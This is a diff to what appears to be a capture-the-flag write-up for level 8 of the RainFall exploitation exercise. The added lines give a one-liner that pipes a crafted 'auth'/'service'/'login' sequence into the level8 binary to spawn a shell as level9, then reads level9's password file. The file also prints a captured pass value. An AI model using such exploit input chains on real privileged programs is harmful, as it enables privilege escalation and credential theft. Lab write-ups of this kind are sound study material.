@@ -93,4 +93,14 @@ cat /home/user/level9/.pass
 c542e581c5ba5162a85f767996e3247ed619ef6c6f7b76a59435545dc6259f8a
 ```
 
+That `cat` forwards a live terminal, so the session above is interactive. To grab the pass with
+no typing, replace the trailing `cat` with the command itself and a `sleep` to hold stdin open
+long enough for the spawned `/bin/sh` to read it (a bare `echo ... ` won't do: it closes stdin
+and the shell dies on EOF before reading):
+
+```bash
+level8@RainFall:~$ { printf 'auth \nservice1234567890abcdef\nlogin\n'; \
+                     sleep 1; printf 'cat /home/user/level9/.pass\n'; sleep 1; } | ./level8
+```
+
 `euid` is level9, so level9's pass reads straight out. `Ressources/exploit.sh` has the one-liner.
